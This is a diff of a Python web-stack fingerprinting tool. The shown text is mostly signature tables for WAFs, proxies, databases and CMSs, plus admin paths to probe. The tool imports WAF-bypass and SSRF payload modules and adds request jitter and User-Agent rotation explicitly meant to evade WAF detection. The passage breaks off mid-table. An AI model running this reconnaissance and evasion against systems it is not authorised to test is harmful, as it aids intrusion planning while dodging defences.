@@ -1,6 +1,6 @@
 #!/usr/bin/env python3
 """
-Application Stack Traceroute v3.5.5 | Intelligent Reconstruction
+Application Stack Traceroute v4.1.0 | Intelligent Reconstruction
 Next-Generation Infrastructure Analysis with Progressive Discovery
 
 FEATURES:
@@ -19,6 +19,7 @@ import requests
 import asyncio
 import aiohttp
 import json
+import math
 import time
 import base64
 import urllib.parse
@@ -37,29 +38,62 @@ from collections import defaultdict
 from datetime import datetime
 from urllib.parse import urlparse, urljoin
 from typing import Dict, List, Optional, Tuple, Set, Any
+from core.paths import RESULTS_BASE_STR, ensure_results_base
+from core import bypass_types
+from core import __version__
+from core.http_session import TimeoutSession
+from core.tools.oob import build_ssrf_payloads, get_default_oob_provider
 import urllib3
 import warnings
 
 # Import advanced modules
 try:
-    from advanced_bypass_engine import (
+    from core.engines.advanced_bypass_engine import (
         ResponseDifferentialAnalyzer,
         BayesianBypassInference,
         BypassConfidence
     )
-    from semantic_bypass_engine import (
+    from core.engines.semantic_bypass_engine import (
         SemanticBypassEngine,
         AttackVector,
-        EvolutionaryMutationEngine
+        EvolutionaryMutationEngine,
+        AnchorTagMutationEngine
     )
-    from graph_attack_planner import (
+    from core.engines.graph_attack_planner import (
         GraphAttackPlanner,
         AttackCategory
     )
+    from core.engines.intelligent_bypass_validator import (
+        IntelligentBypassValidator,
+        ValidationConfidence
+    )
     ADVANCED_MODULES_AVAILABLE = True
-except ImportError:
+except ImportError as e:
     ADVANCED_MODULES_AVAILABLE = False
-    print("⚠️  Advanced modules not available - using standard tests only")
+    print(f"⚠️  Advanced modules not available - using standard tests only ({e})")
+
+# SQLite Learning System
+try:
+    from core.learning.learning_db import LearningDB, _hash_target, _build_stack_signature
+    LEARNING_DB_AVAILABLE = True
+except ImportError:
+    LEARNING_DB_AVAILABLE = False
+
+# Optional debug logger (same module used by the crawler)
+try:
+    from core.debug_logger import DebugLogger, DebugSession
+    DEBUG_LOGGER_AVAILABLE = True
+except ImportError:
+    try:
+        import sys as _sys
+        from pathlib import Path as _Path
+        _parent = str(_Path(__file__).parent.parent)
+        if _parent not in _sys.path:
+            _sys.path.insert(0, _parent)
+        from debug_logger import DebugLogger, DebugSession
+        DEBUG_LOGGER_AVAILABLE = True
+    except ImportError:
+        DEBUG_LOGGER_AVAILABLE = False
 
 # Suppress SSL warnings for security testing
 urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
@@ -67,27 +101,72 @@ warnings.filterwarnings('ignore', message='Unverified HTTPS request')
 
 
 class RateLimiter:
-    """Rate limiter to prevent overwhelming target servers"""
+    """Rate limiter with jitter to prevent overwhelming target servers and avoid WAF detection"""
 
-    def __init__(self, requests_per_second: float = 2.0):
+    def __init__(self, requests_per_second: float = 2.0, jitter: float = 0.3):
         self.delay = 1.0 / requests_per_second
+        self.jitter = jitter  # Random jitter factor (0.0 - 1.0)
         self.last_request = 0
         self.lock = threading.Lock()
 
+    def _jittered_delay(self) -> float:
+        """Calculate delay with random jitter to avoid detection patterns"""
+        base = self.delay
+        if self.jitter > 0:
+            base += random.uniform(0, self.delay * self.jitter)
+        return base
+
     def wait(self):
-        """Wait if necessary to respect rate limit"""
+        """Wait if necessary to respect rate limit with jitter"""
         with self.lock:
             elapsed = time.time() - self.last_request
-            if elapsed < self.delay:
-                time.sleep(self.delay - elapsed)
+            target_delay = self._jittered_delay()
+            if elapsed < target_delay:
+                time.sleep(target_delay - elapsed)
             self.last_request = time.time()
 
     async def await_async(self):
-        """Async version of wait"""
+        """Async version of wait with jitter"""
         elapsed = time.time() - self.last_request
-        if elapsed < self.delay:
-            await asyncio.sleep(self.delay - elapsed)
+        target_delay = self._jittered_delay()
+        if elapsed < target_delay:
+            await asyncio.sleep(target_delay - elapsed)
         self.last_request = time.time()
+
+
+# Expanded User-Agent pool for rotation (modern browsers across platforms)
+USER_AGENT_POOL = [
+    # Chrome - Windows
+    'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36',
+    'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/119.0.0.0 Safari/537.36',
+    'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/121.0.0.0 Safari/537.36',
+    # Chrome - macOS
+    'Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36',
+    'Mozilla/5.0 (Macintosh; Intel Mac OS X 14_2_1) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36',
+    # Chrome - Linux
+    'Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36',
+    'Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/119.0.0.0 Safari/537.36',
+    # Firefox - Windows
+    'Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:121.0) Gecko/20100101 Firefox/121.0',
+    'Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:120.0) Gecko/20100101 Firefox/120.0',
+    # Firefox - macOS
+    'Mozilla/5.0 (Macintosh; Intel Mac OS X 14.2; rv:121.0) Gecko/20100101 Firefox/121.0',
+    # Firefox - Linux
+    'Mozilla/5.0 (X11; Linux x86_64; rv:121.0) Gecko/20100101 Firefox/121.0',
+    'Mozilla/5.0 (X11; Linux x86_64; rv:120.0) Gecko/20100101 Firefox/120.0',
+    # Edge
+    'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36 Edg/120.0.0.0',
+    # Safari - macOS
+    'Mozilla/5.0 (Macintosh; Intel Mac OS X 14_2_1) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.2 Safari/605.1.15',
+    'Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.1 Safari/605.1.15',
+    # Safari - iOS
+    'Mozilla/5.0 (iPhone; CPU iPhone OS 17_2_1 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.2 Mobile/15E148 Safari/604.1',
+]
+
+
+def get_random_user_agent() -> str:
+    """Get a random User-Agent string from the pool"""
+    return random.choice(USER_AGENT_POOL)
 
 
 class ProgressiveStackAnalyzer:
@@ -95,11 +174,64 @@ class ProgressiveStackAnalyzer:
     Analyzes infrastructure stack progressively using header timeline,
     behavioral testing, and timing analysis for accurate reconstruction.
     """
-    
+
+    # Maps known component aliases to a canonical technology family.
+    # Used to deduplicate layers that represent the same technology detected
+    # via different fingerprint categories (e.g. nodejs vs nodejs_express).
+    _TECH_FAMILY: Dict[str, str] = {
+        # Node.js / Express
+        'nodejs_express': 'nodejs', 'express': 'nodejs',
+        # Ruby
+        'rails': 'ruby_on_rails', 'ruby_on_rails': 'ruby_on_rails',
+        # Python
+        'django': 'python_django', 'python_django': 'python_django',
+        'flask': 'python_flask',
+        # PHP
+        'laravel': 'php_laravel', 'php_laravel': 'php_laravel',
+        # Java
+        'spring': 'java_spring', 'spring_boot': 'java_spring', 'java_spring': 'java_spring',
+        # .NET
+        'aspnet': 'dotnet', 'aspnet_core': 'dotnet', 'dotnet': 'dotnet',
+        # Imperva / Incapsula — same vendor
+        'imperva': 'imperva', 'imperva_incapsula': 'imperva', 'imperva_waf': 'imperva',
+        # Cloudflare — CDN, WAF, Cache, Workers are all one vendor hop
+        'cloudflare': 'cloudflare',
+        'cloudflare_waf': 'cloudflare',
+        'cloudflare_cache': 'cloudflare',
+        'cloudflare_workers': 'cloudflare',
+        'cloudflare_cdn': 'cloudflare',
+        'cloudflare_pages': 'cloudflare',
+        # Akamai
+        'akamai': 'akamai', 'akamai_waf': 'akamai', 'akamai_cdn': 'akamai',
+        'akamai_kona': 'akamai',
+        # Fastly
+        'fastly': 'fastly', 'fastly_shield': 'fastly',
+        # nginx — proxy and reverse-proxy are the same binary
+        'nginx': 'nginx', 'nginx_proxy': 'nginx', 'nginx_ingress': 'nginx',
+        # Apache
+        'apache': 'apache', 'apache_traffic_server': 'apache',
+        # HAProxy
+        'haproxy': 'haproxy',
+        # Varnish
+        'varnish': 'varnish',
+        # Squid
+        'squid': 'squid',
+        # AWS
+        'aws_cloudfront': 'aws_cloudfront',
+        'aws_alb': 'aws_lb', 'aws_nlb': 'aws_lb', 'aws_elb': 'aws_lb',
+        # GCP
+        'gcp_lb': 'gcp_lb', 'gcp_cloud_armor': 'gcp_lb',
+        # Citrix / NetScaler
+        'citrix_netscaler': 'citrix_netscaler', 'citrix_netscaler_lb': 'citrix_netscaler',
+        'netscaler': 'citrix_netscaler',
+        # F5
+        'f5_big_ip': 'f5', 'f5_asm': 'f5', 'f5': 'f5',
+    }
+
     def __init__(self, target_url: str):
         self.target_url = target_url.rstrip('/')
         self.parsed_url = urlparse(target_url)
-        self.session = requests.Session()
+        self.session = TimeoutSession()
         self.session.verify = False
 
         # Rate limiter to prevent overwhelming target
@@ -554,7 +686,7 @@ class ProgressiveStackAnalyzer:
                         'error_pages': ['request denied by usp secure entry server']
                     },
                     'varnish': {
-                        'headers': ['x-varnish', 'via'],
+                        'headers': ['x-varnish'],  # via rimosso: non discriminante per WAF
                         'cookies': [],
                         'response_codes': [403, 503],
                         'body_patterns': ['varnish', 'guru meditation'],
@@ -611,7 +743,8 @@ class ProgressiveStackAnalyzer:
                     'behavioral_paths': []
                 },
                 'gcp_lb': {
-                    'headers': ['via'],
+                    'headers': [],
+                    'via_patterns': ['1.1 google', '1.1 gfe', 'gfe'],
                     'body_patterns': ['google cloud load balancer', 'gclb'],
                     'behavioral_paths': []
                 },
@@ -621,7 +754,7 @@ class ProgressiveStackAnalyzer:
                     'behavioral_paths': []
                 },
                 'citrix_netscaler_lb': {
-                    'headers': ['ns_af', 'via'],
+                    'headers': ['ns_af'],  # via rimosso: troppo generico
                     'body_patterns': ['netscaler'],
                     'behavioral_paths': []
                 }
@@ -629,23 +762,26 @@ class ProgressiveStackAnalyzer:
 
             'proxy_detection': {
                 'varnish': {
-                    'headers': ['x-varnish', 'via'],
-                    'body_patterns': ['varnish'],
+                    'headers': ['x-varnish'],  # via rimosso: usato da Fastly, Varnish, molti altri
+                    'via_patterns': ['varnish'],
+                    'body_patterns': ['varnish', 'guru meditation'],
                     'behavioral_paths': ['/varnish-status']
                 },
                 'squid': {
-                    'headers': ['x-squid', 'via'],
+                    'headers': ['x-squid-error', 'x-cache-lookup'],  # x-squid non standard; via rimosso
+                    'via_patterns': ['squid'],
                     'body_patterns': ['squid', 'cache access denied'],
                     'behavioral_paths': []
                 },
                 'nginx_proxy': {
-                    'headers': ['x-nginx-proxy', 'via'],
+                    'headers': ['x-nginx-proxy'],  # via rimosso: nginx non si identifica via Via
                     'body_patterns': ['nginx'],
                     'behavioral_paths': []
                 },
                 'apache_traffic_server': {
-                    'headers': ['via', 'x-ats-request-id'],
-                    'body_patterns': ['apache traffic server', 'ats'],
+                    'headers': ['x-ats-request-id', 'x-check-cacheable'],  # via rimosso
+                    'via_patterns': ['traffic-server', 'ats/'],
+                    'body_patterns': ['apache traffic server'],
                     'behavioral_paths': []
                 },
                 'traefik': {
@@ -654,7 +790,7 @@ class ProgressiveStackAnalyzer:
                     'behavioral_paths': ['/api', '/dashboard']
                 },
                 'envoy_proxy': {
-                    'headers': ['x-envoy-upstream-service-time', 'server'],
+                    'headers': ['x-envoy-upstream-service-time', 'x-envoy-decorator-operation'],
                     'body_patterns': ['envoy'],
                     'behavioral_paths': []
                 }
@@ -662,9 +798,14 @@ class ProgressiveStackAnalyzer:
 
             'api_gateway_detection': {
                 'kong': {
-                    'headers': ['x-kong-proxy-latency', 'x-kong-upstream-latency', 'via'],
+                    'headers': ['x-kong-proxy-latency', 'x-kong-upstream-latency',
+                                'x-kong-request-id'],
+                    # Via pattern: some kong setups expose "Via: 1.1 kong" (15 pts, not 40)
+                    'via_patterns': ['kong'],
                     'body_patterns': ['kong', 'kong gateway'],
-                    'behavioral_paths': ['/']
+                    # Multiple behavioral paths give more coverage;
+                    # /api /v1 /v2 are common API gateway entry points
+                    'behavioral_paths': ['/api', '/v1', '/v2', '/health', '/status', '/'],
                 },
                 'aws_api_gateway': {
                     'headers': ['x-amzn-requestid', 'x-amzn-trace-id', 'x-amz-apigw-id'],
@@ -738,12 +879,16 @@ class ProgressiveStackAnalyzer:
                     'behavioral_paths': []
                 },
                 'cloudflare_workers': {
-                    'headers': ['cf-ray', 'cf-worker'],
+                    # cf-ray / cf-cache-status identify Cloudflare's EDGE (present on
+                    # every Cloudflare site), not Workers specifically — keying off
+                    # them reported Workers on any Cloudflare site (F1/F8). Workers
+                    # needs a Workers-specific signal.
+                    'headers': ['cf-worker'],
                     'body_patterns': ['cloudflare workers', 'workers.dev'],
                     'behavioral_paths': []
                 },
                 'netlify_functions': {
-                    'headers': ['x-nf-request-id', 'server'],
+                    'headers': ['x-nf-request-id', 'x-netlify'],
                     'body_patterns': ['netlify', 'netlify functions'],
                     'behavioral_paths': []
                 },
@@ -815,6 +960,336 @@ class ProgressiveStackAnalyzer:
                 }
             },
 
+            # Database inference: DB non è mai esposto direttamente via HTTP.
+            # La detection è inferenziale: errori nel body, header proxy-DB,
+            # correlazione con backend rilevato, path admin (phpmyadmin ecc.)
+            #
+            # Campi per ogni fingerprint:
+            #   proxy_headers      – header HTTP specifici del DB/proxy (segnale forte)
+            #   error_patterns     – regex negli error body 500 (segnale forte)
+            #   body_patterns      – pattern in qualsiasi body (segnale medio)
+            #   stack_trace_patterns – nomi di libreria in stack trace (segnale medio)
+            #   tech_headers       – dict {header_name: substring_to_match}
+            #                        es. {'X-Powered-By': 'php'} → MySQL probabile
+            #                        empty string value = solo presenza dell'header
+            #   cookie_patterns    – cookie name substrings che indicano il backend
+            #   backend_correlation – linguaggi rilevati che correlano con questo DB
+            #   behavioral_paths   – path admin/diagnostici da sondare (segnale debole)
+            'database_detection': {
+                'mysql_mariadb': {
+                    'proxy_headers': ['x-mysql-proxy'],
+                    'error_patterns': [
+                        'you have an error in your sql syntax',
+                        'mysql_fetch_array', 'mysql_num_rows',
+                        'call to undefined function mysql',
+                        'supplied argument is not a valid mysql result',
+                        'com.mysql.jdbc', 'pdo::prepare', 'pdoexception',
+                        'access denied for user.*@.*mysql',
+                        'table.*doesn.*exist', 'unknown column.*in.*field list',
+                        'mysql server has gone away',
+                        'lost connection to mysql server',
+                        'incorrect integer value',
+                        'data too long for column',
+                    ],
+                    'body_patterns': [],
+                    'stack_trace_patterns': [
+                        'mysqli_', 'pdo\\\\mysql', 'doctrine\\\\dbal',
+                        'illuminate\\\\database', 'laravel.*database',
+                        'propel', 'zend_db',
+                    ],
+                    'tech_headers': {'X-Powered-By': 'php'},
+                    'cookie_patterns': ['PHPSESSID', 'phpsessid'],
+                    'backend_correlation': ['php', 'ruby', 'perl', 'python'],
+                    'behavioral_paths': ['/phpmyadmin', '/pma', '/adminer',
+                                         '/mysql', '/db', '/database'],
+                },
+                'postgresql': {
+                    'proxy_headers': ['x-pgbouncer'],
+                    'error_patterns': [
+                        'pg_query', 'pg_execute', 'pgerror',
+                        'activerecord::statementinvalid',
+                        'org.postgresql.util.psqlexception',
+                        'unterminated quoted string at or near',
+                        'pg_hba.conf entry for host',
+                        'fatal: password authentication failed for user',
+                        'dbal\\\\driver\\\\pdopgsqlexception',
+                        'relation.*does not exist',
+                        'column.*does not exist',
+                        'operator does not exist',
+                        'syntax error at or near',
+                        'invalid input syntax for type',
+                    ],
+                    'body_patterns': [],
+                    'stack_trace_patterns': [
+                        'activerecord', 'psycopg2', 'asyncpg',
+                        'pg.pool', 'node-postgres', 'sequelize.*postgres',
+                        'knex.*pg', 'sqlalchemy.*postgresql',
+                    ],
+                    'tech_headers': {
+                        'X-Runtime': '',         # Ruby/Rails → PostgreSQL
+                        'X-Powered-By': 'ruby',
+                    },
+                    'cookie_patterns': ['_session', '__Host-'],
+                    'backend_correlation': ['ruby', 'python', 'java', 'golang', 'nodejs'],
+                    'behavioral_paths': [],
+                },
+                'mssql': {
+                    # Microsoft SQL Server — stack Windows/ASP.NET/dotnet
+                    'proxy_headers': [],
+                    'error_patterns': [
+                        'microsoft ole db provider for sql server',
+                        'unclosed quotation mark after the character string',
+                        'incorrect syntax near',
+                        'microsoft sql native client',
+                        'sqlexception.*sql server',
+                        'odbc sql server driver',
+                        'mssqlexception', 'sqlserver.*error',
+                        'server error in.*application',
+                        'conversion failed when converting',
+                        'invalid column name',
+                        'object name.*is invalid',
+                    ],
+                    'body_patterns': [],
+                    'stack_trace_patterns': [
+                        'system.data.sqlclient', 'microsoft.data.sqlclient',
+                        'entityframework', 'dapper', 'sqlconnection',
+                        'system.data.entity',
+                    ],
+                    'tech_headers': {
+                        'X-AspNet-Version': '',    # .NET → MSSQL
+                        'X-AspNetMvc-Version': '',
+                        'X-Powered-By': 'asp.net',
+                    },
+                    'cookie_patterns': ['ASP.NET_SessionId', 'ASPSESSIONid',
+                                        '.ASPXAUTH', '.AspNet.'],
+                    'backend_correlation': ['dotnet', 'asp.net', 'java'],
+                    'behavioral_paths': [],
+                },
+                'sqlite': {
+                    # SQLite — tipico in app piccole, dev, Django/Flask senza config DB
+                    'proxy_headers': [],
+                    'error_patterns': [
+                        'sqlite3.operationalerror',
+                        'sqlite3.integrityerror',
+                        'sqlite3.databaseerror',
+                        'unable to open database file',
+                        'disk i/o error',
+                        'database disk image is malformed',
+                        'no such table',
+                        'no such column',
+                        'sqlite error',
+                    ],
+                    'body_patterns': [],
+                    'stack_trace_patterns': [
+                        'sqlite3', 'better-sqlite3', 'sqlalchemy.*sqlite',
+                        'django.*sqlite', 'sequelize.*sqlite',
+                    ],
+                    'tech_headers': {},
+                    'cookie_patterns': ['sessionid', 'django_session'],
+                    'backend_correlation': ['python', 'php', 'ruby', 'nodejs'],
+                    'behavioral_paths': [],
+                },
+                'mongodb': {
+                    'proxy_headers': ['x-mongodb-proxy'],
+                    'error_patterns': [
+                        'mongoerror', 'bsontypeerror', 'mongoclient',
+                        'mongoexception', 'e11000 duplicate key error',
+                        'failed to connect to.*27017', 'mongod',
+                        'mongowriteconcernerror',
+                        'mongonetworkerror',
+                        'queryfailed.*mongo',
+                    ],
+                    'body_patterns': ['"_id":', '"$oid":'],
+                    'stack_trace_patterns': [
+                        'mongoose', 'mongodb\\\\driver', 'pymongo',
+                        'motor', 'mongoengine',
+                    ],
+                    'tech_headers': {},
+                    'cookie_patterns': ['connect.sid'],  # Express/Node → spesso MongoDB
+                    'backend_correlation': ['nodejs', 'python', 'ruby'],
+                    'behavioral_paths': [],
+                },
+                'cassandra': {
+                    # Cassandra — wide-column store, usato spesso con Java/Python
+                    'proxy_headers': [],
+                    'error_patterns': [
+                        'cassandraexception', 'com.datastax.driver',
+                        'com.datastax.oss', 'nohodeavailableexception',
+                        'invalidquerymessage', 'unavailableexception',
+                        'cassandra.policies', 'readtimeoutexception',
+                        'writetimeoutexception',
+                    ],
+                    'body_patterns': [],
+                    'stack_trace_patterns': [
+                        'datastax', 'cassandra-driver', 'astra',
+                        'com.datastax', 'cassandra.cluster',
+                    ],
+                    'tech_headers': {},
+                    'cookie_patterns': [],
+                    'backend_correlation': ['java', 'python', 'nodejs'],
+                    'behavioral_paths': [],
+                },
+                'couchdb': {
+                    # CouchDB — document store, API REST nativa su porta 5984
+                    'proxy_headers': [],
+                    'error_patterns': [
+                        '"error".*"not_found"', '"error".*"bad_request"',
+                        '"error".*"unauthorized"',
+                        'org.apache.couchdb',
+                        '"reason".*"missing"',
+                    ],
+                    'body_patterns': ['"_rev":', '"_id":', '"total_rows":', '"offset":'],
+                    'stack_trace_patterns': [
+                        'pouchdb', 'cradle', 'nano.*couch',
+                        'cloudant', 'couchdb',
+                    ],
+                    'tech_headers': {},
+                    'cookie_patterns': ['AuthSession'],  # CouchDB usa AuthSession cookie
+                    'backend_correlation': ['nodejs', 'python', 'erlang'],
+                    'behavioral_paths': ['/_utils/', '/_all_dbs', '/_active_tasks'],
+                },
+                # Redis è un cache layer, non un DB — già gestito in cache_layer_detection.
+                # Non duplicato qui per evitare classificazione errata.
+                'elasticsearch': {
+                    'proxy_headers': ['x-elastic-product'],
+                    'error_patterns': [
+                        'indexnotfoundexception', 'index_not_found_exception',
+                        'no alive nodes found in your cluster',
+                        'elasticsearch.exceptions',
+                        'org.elasticsearch',
+                        'shardsfailedException',
+                        'strictdynamicmappingexception',
+                        'mapperparsingexception',
+                    ],
+                    'body_patterns': ['"_shards":', '"hits":', '"_index":',
+                                      '"timed_out":', 'elasticsearch'],
+                    'stack_trace_patterns': [
+                        'elasticsearch-py', 'org.elasticsearch',
+                        'spring-data-elasticsearch',
+                    ],
+                    'tech_headers': {'X-Elastic-Product': ''},
+                    'cookie_patterns': [],
+                    'backend_correlation': [],
+                    'behavioral_paths': ['/_cat/health', '/_cluster/health',
+                                          '/_cat/indices', '/_nodes'],
+                },
+                'opensearch': {
+                    # OpenSearch — fork Elasticsearch (AWS); distingue per header
+                    'proxy_headers': ['x-opensearch-product'],
+                    'error_patterns': [
+                        'opensearchexception', 'org.opensearch',
+                        'indexnotfoundexception', 'no alive nodes found',
+                        'opensearch.exceptions',
+                    ],
+                    'body_patterns': ['"_shards":', '"hits":', '"_index":', '"opensearch"'],
+                    'stack_trace_patterns': [
+                        'opensearch-py', 'org.opensearch',
+                        'spring-data-opensearch',
+                    ],
+                    'tech_headers': {'X-OpenSearch-Product': ''},
+                    'cookie_patterns': [],
+                    'backend_correlation': [],
+                    'behavioral_paths': ['/_cluster/health', '/_cat/health',
+                                          '/_cat/indices'],
+                },
+                'neo4j': {
+                    # Neo4j — graph database, API Bolt/HTTP su porta 7474/7687
+                    'proxy_headers': [],
+                    'error_patterns': [
+                        'neo4j.exceptions', 'neoclienterror',
+                        'org.neo4j', 'cypher syntax error',
+                        'neo4j.v1', 'neo4j.exceptions.cypher',
+                        'clienterror.statement.syntaxerror',
+                    ],
+                    'body_patterns': ['"neo4j"', '"nodes":', '"relationships":',
+                                      '"columns":', '"data":'],
+                    'stack_trace_patterns': [
+                        'neo4j-driver', 'py2neo', 'neomodel',
+                        'spring-data-neo4j', 'neo4j.GraphDatabase',
+                    ],
+                    'tech_headers': {},
+                    'cookie_patterns': [],
+                    'backend_correlation': ['java', 'python', 'nodejs'],
+                    'behavioral_paths': ['/browser/', '/db/neo4j/tx'],
+                },
+                'influxdb': {
+                    # InfluxDB — time series database, API HTTP nativa
+                    'proxy_headers': ['x-influxdb-version', 'x-influxdb-build'],
+                    'error_patterns': [
+                        'influxdb', 'influxerror', 'influxql',
+                        'error parsing query', 'field type conflict',
+                        'retention policy not found',
+                    ],
+                    'body_patterns': ['"results":', '"series":', '"statement_id":'],
+                    'stack_trace_patterns': [
+                        'influxdb-client', 'influxdb3-python',
+                        'com.influxdb', 'influxdb_client',
+                    ],
+                    'tech_headers': {'X-Influxdb-Version': '', 'X-Influxdb-Build': ''},
+                    'cookie_patterns': [],
+                    'backend_correlation': ['python', 'golang', 'nodejs'],
+                    'behavioral_paths': ['/ping', '/health', '/api/v2/health'],
+                },
+                'solr': {
+                    # Apache Solr — search engine, API HTTP su porta 8983
+                    'proxy_headers': [],
+                    'error_patterns': [
+                        'org.apache.solr', 'solrexception',
+                        'remote solr server returned', 'solrquery',
+                        'parseerror.*solr', 'solr.common',
+                    ],
+                    'body_patterns': ['"responseheader":', '"qtime":', '"numfound":',
+                                      '"solr"'],
+                    'stack_trace_patterns': [
+                        'solrj', 'pysolr', 'sunspot', 'acts_as_solr',
+                        'org.apache.solr',
+                    ],
+                    'tech_headers': {},
+                    'cookie_patterns': [],
+                    'backend_correlation': ['java', 'ruby', 'python'],
+                    'behavioral_paths': ['/solr/admin/', '/solr/#/'],
+                },
+                'clickhouse': {
+                    # ClickHouse — OLAP columnar DB, API HTTP su porta 8123
+                    'proxy_headers': ['x-clickhouse-server-display-name',
+                                      'x-clickhouse-query-id'],
+                    'error_patterns': [
+                        'db::exception', 'clickhouse exception',
+                        'code:.*db::exception', 'unknown table',
+                        'there is no query to execute',
+                        'clickhouse.driver',
+                    ],
+                    'body_patterns': ['"meta":', '"data":', '"rows":', '"statistics":'],
+                    'stack_trace_patterns': [
+                        'clickhouse-driver', 'clickhouse-connect',
+                        'asynch', 'com.clickhouse',
+                    ],
+                    'tech_headers': {'X-ClickHouse-Server-Display-Name': '', 'X-ClickHouse-Query-Id': ''},
+                    'cookie_patterns': [],
+                    'backend_correlation': ['python', 'golang', 'java'],
+                    'behavioral_paths': ['/?query=SELECT+1', '/play'],
+                },
+                'oracle': {
+                    'proxy_headers': [],
+                    'error_patterns': [
+                        'ora-00001', 'ora-00907', 'ora-01017', 'ora-12541',
+                        'oracle.jdbc', 'java.sql.sqlrecoverableexception',
+                        'oracle error', 'cx_oracle',
+                        'ora-00933', 'ora-00942', 'ora-01722',
+                        'oracle.*violation of unique constraint',
+                    ],
+                    'body_patterns': [],
+                    'stack_trace_patterns': [
+                        'oracle.jdbc', 'cx_oracle', 'oracle.ucp',
+                        'orawrap', 'spring.*oracle', 'hibernate.*oracle',
+                    ],
+                    'tech_headers': {},
+                    'cookie_patterns': [],
+                    'backend_correlation': ['java', 'php', 'python'],
+                    'behavioral_paths': [],
+                },
+            },
+
             'cache_layer_detection': {
                 'redis': {
                     'headers': ['x-redis-cache', 'x-cache-redis'],
@@ -860,12 +1335,12 @@ class ProgressiveStackAnalyzer:
                     'behavioral_paths': []
                 },
                 'django': {
-                    'headers': ['x-frame-options'],
-                    'body_patterns': ['django', 'csrfmiddlewaretoken'],
-                    'behavioral_paths': ['/admin']
+                    'headers': [],  # x-frame-options is too generic (used by many frameworks)
+                    'body_patterns': ['django', 'csrfmiddlewaretoken', 'django-debug-toolbar'],
+                    'behavioral_paths': ['/admin', '/django-admin', '/__debug__']
                 },
                 'flask': {
-                    'headers': ['server'],
+                    'headers': ['server:.*werkzeug', 'server:.*python'],
                     'body_patterns': ['werkzeug', 'flask'],
                     'behavioral_paths': []
                 },
@@ -875,7 +1350,7 @@ class ProgressiveStackAnalyzer:
                     'behavioral_paths': []
                 },
                 'fastapi': {
-                    'headers': ['server'],
+                    'headers': ['server:.*uvicorn', 'server:.*starlette'],
                     'body_patterns': ['fastapi', 'swagger', 'openapi'],
                     'behavioral_paths': ['/docs', '/openapi.json']
                 },
@@ -1014,7 +1489,120 @@ class ProgressiveStackAnalyzer:
                     'behavioral_paths': [],
                     'error_patterns': ['go runtime', 'panic']
                 }
-            }
+            },
+
+            'cms_detection': {
+                'wordpress': {
+                    'headers': ['x-pingback'],
+                    'cookies': ['wordpress_', 'wp-settings-', 'wordpress_logged_in', 'wp_lang'],
+                    'body_patterns': [
+                        'wp-content/', 'wp-includes/', '/wp-json/', 'xmlrpc.php',
+                        'wp-embed.min.js', 'wp-emoji-release.min.js'
+                    ],
+                    'behavioral_paths': ['/wp-login.php', '/wp-admin/', '/wp-json/wp/v2/'],
+                    'tech_headers': {'x-pingback': 'xmlrpc.php'},
+                },
+                'drupal': {
+                    'headers': ['x-drupal-cache', 'x-drupal-dynamic-cache', 'x-generator'],
+                    'cookies': ['SESS', 'SSESS', 'Drupal.visitor.'],
+                    'body_patterns': [
+                        'sites/default/files', 'drupal.js', 'Drupal.settings',
+                        '/sites/all/', 'drupal/misc/'
+                    ],
+                    'behavioral_paths': ['/user/login', '/node', '/?q=user/login'],
+                    'tech_headers': {'x-generator': 'Drupal'},
+                },
+                'joomla': {
+                    'headers': [],
+                    'cookies': ['joomla_user_state', 'joomla_session'],
+                    'body_patterns': [
+                        '/media/jui/', '/components/com_', '/templates/system/',
+                        'mootools-core', 'joomla!'
+                    ],
+                    'behavioral_paths': ['/administrator/', '/administrator/index.php'],
+                    'tech_headers': {},
+                },
+                'typo3': {
+                    'headers': [],
+                    'cookies': ['fe_typo_user', 'be_typo_user'],
+                    'body_patterns': [
+                        'typo3temp', '/typo3conf/', 'typo3/sysext', 'TYPO3'
+                    ],
+                    'behavioral_paths': ['/typo3/', '/typo3/backend.php'],
+                    'tech_headers': {},
+                },
+                'magento': {
+                    'headers': ['x-magento-cache-control', 'x-magento-vary', 'x-magento-cache-debug'],
+                    'cookies': ['frontend', 'adminhtml', 'PHPSESSID'],
+                    'body_patterns': [
+                        'mage/', 'Mage.Cookies', '/skin/frontend/', 'js/mage/',
+                        'Magento_Ui', 'data-mage-init'
+                    ],
+                    'behavioral_paths': ['/admin', '/downloader/'],
+                    'tech_headers': {'x-magento-cache-debug': ''},
+                },
+                'shopify': {
+                    'headers': ['x-shopify-stage', 'x-shopify-request-id', 'x-shopid', 'x-shardid'],
+                    'cookies': ['_shopify_', '_session_id', 'cart'],
+                    'body_patterns': [
+                        'Shopify.', '/cdn.shopify.com/', 'myshopify.com',
+                        'shopify_pay', 'window.Shopify'
+                    ],
+                    'behavioral_paths': ['/admin', '/checkout', '/cart'],
+                    'tech_headers': {},
+                },
+                'prestashop': {
+                    'headers': [],
+                    'cookies': ['PrestaShop-', 'id_cart', 'id_currency', 'id_lang'],
+                    'body_patterns': [
+                        'prestashop', '/modules/blockcart/', 'var prestashop',
+                        'PrestaShop', 'id_product'
+                    ],
+                    'behavioral_paths': ['/admin', '/index.php?controller=authentication'],
+                    'tech_headers': {},
+                },
+                'woocommerce': {
+                    'headers': [],
+                    'cookies': ['woocommerce_', 'wc_cart_hash_', 'woocommerce_items_in_cart'],
+                    'body_patterns': [
